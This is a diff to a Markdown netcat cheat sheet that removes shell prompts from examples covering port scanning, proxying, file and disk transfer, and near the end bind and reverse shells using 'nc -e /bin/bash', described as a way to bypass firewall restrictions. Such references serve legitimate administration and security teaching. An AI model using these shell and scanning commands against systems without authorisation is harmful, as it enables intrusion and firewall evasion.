@@ -16,13 +16,13 @@ tags:
 Connect to a host located anywhere
 
 ```shell script
-$ nc [options] [host] [port]
+nc [options] [host] [port]
 ```
 
 Listen for incoming connections
 
 ```shell script
-$ nc -lp port [host] [port]
+nc -lp port [host] [port]
 ```
 
 ### Option examples
@@ -46,13 +46,13 @@ $ nc -lp port [host] [port]
 Server (192.168.1.9)
 
 ```shell script
-$ nc -lv 8000
+nc -lv 8000
 ```
 
 Client
 
 ```shell script
-$ nc 192.168.1.9 8000
+nc 192.168.1.9 8000
 ```
 
 ## Netcat Examples
@@ -76,25 +76,25 @@ echo "" | nc -zv -wl 192.168.1.1 801-805
 Scan ports between 21 to 25
 
 ```shell script
-$ nc -zvn 192.168.1.1 21-25
+nc -zvn 192.168.1.1 21-25
 ```
 
 Scan ports 22, 3306 and 8080
 
 ```shell script
-$ nc -zvn 192.168.1.1 22 3306 8080
+nc -zvn 192.168.1.1 22 3306 8080
 ```
 
 ### Proxy and port forwarding
 
 ```shell script
-$ nc -lp 8001 -c "nc 127.0.0.1 8000"
+nc -lp 8001 -c "nc 127.0.0.1 8000"
 ```
 
 or
 
 ```shell script
-$ nc -l 8001 | nc 127.0.0.1 8000
+nc -l 8001 | nc 127.0.0.1 8000
 ```
 
 Create a tunnel from one local port to another
@@ -104,13 +104,13 @@ Create a tunnel from one local port to another
 Server (192.168.1.9)
 
 ```shell script
-$ nc -lv 8000 < file.txt
+nc -lv 8000 < file.txt
 ```
 
 Client
 
 ```shell script
-$ nc -nv 192.168.1.9 8000 > file.txt
+nc -nv 192.168.1.9 8000 > file.txt
 ```
 
 Suppose you want to transfer a file “file.txt” from server A to client B.
@@ -120,13 +120,13 @@ Suppose you want to transfer a file “file.txt” from server A to client B.
 Server (192.168.1.9)
 
 ```shell script
-$ nc -lv 8000 > file.txt
+nc -lv 8000 > file.txt
 ```
 
 Client
 
 ```shell script
-$ nc 192.168.1.9 8000 < file.txt
+nc 192.168.1.9 8000 < file.txt
 ```
 
 Suppose you want to transfer a file “file.txt” from client B to server A:
@@ -136,13 +136,13 @@ Suppose you want to transfer a file “file.txt” from client B to server A:
 Server (192.168.1.9)
 
 ```shell script
-$ tar -cvf – dir_name | nc -l 8000
+tar -cvf – dir_name | nc -l 8000
 ```
 
 Client
 
 ```shell script
-$ nc -n 192.168.1.9 8000 | tar -xvf -
+nc -n 192.168.1.9 8000 | tar -xvf -
 ```
 
 Suppose you want to transfer a directory over the network from A to B.
@@ -152,13 +152,13 @@ Suppose you want to transfer a directory over the network from A to B.
 Server (192.168.1.9)
 
 ```shell script
-$ openssl enc -des3 -in file.txt -pass pass:password | nc -l 8000
+openssl enc -des3 -in file.txt -pass pass:password | nc -l 8000
 ```
 
 Client
 
 ```shell script
-$ nc 192.168.1.9 8000 | openssl enc -des3 -d -pass pass:password -out file.txt
+nc 192.168.1.9 8000 | openssl enc -des3 -d -pass pass:password -out file.txt
 ```
 
 Encrypt data before transfering over the network
@@ -168,13 +168,13 @@ Encrypt data before transfering over the network
 Server (192.168.1.9)
 
 ```shell script
-$ dd if=/dev/sda | nc -l 8000
+dd if=/dev/sda | nc -l 8000
 ```
 
 Client
 
 ```shell script
-$ nc -n 192.168.1.9 8000 | dd of=/dev/sda
+nc -n 192.168.1.9 8000 | dd of=/dev/sda
 ```
 
 Cloning a linux PC is very simple. Suppose your system disk is /dev/sda
@@ -184,13 +184,13 @@ Cloning a linux PC is very simple. Suppose your system disk is /dev/sda
 Server (192.168.1.9)
 
 ```shell script
-$ cat video.avi | nc -l 8000
+cat video.avi | nc -l 8000
 ```
 
 Client
 
 ```shell script
-$ nc 192.168.1.9 8000 | mplayer -vo x11 -cache 3000 -
+nc 192.168.1.9 8000 | mplayer -vo x11 -cache 3000 -
 ```
 
 Streaming video with netcat
@@ -200,13 +200,13 @@ Streaming video with netcat
 Server (192.168.1.9)
 
 ```shell script
-$ nc -lv 8000 -e /bin/bash
+nc -lv 8000 -e /bin/bash
 ```
 
 Client
 
 ```shell script
-$ nc 192.168.1.9 8000
+nc 192.168.1.9 8000
 ```
 
 We have used remote Shell using the telnet and ssh but what if they are not installed and we do not have the permission
@@ -217,13 +217,13 @@ to install them, then we can create remote shell using netcat also.
 Server (192.168.1.9)
 
 ```shell script
-$ nc -lv 8000
+nc -lv 8000
 ```
 
 Client
 
 ```shell script
-$ nc 192.168.1.9 8000 -v -e /bin/bash
+nc 192.168.1.9 8000 -v -e /bin/bash
 ```
 
 Reverse shells are often used to bypass the firewall restrictions like blocked inbound connections
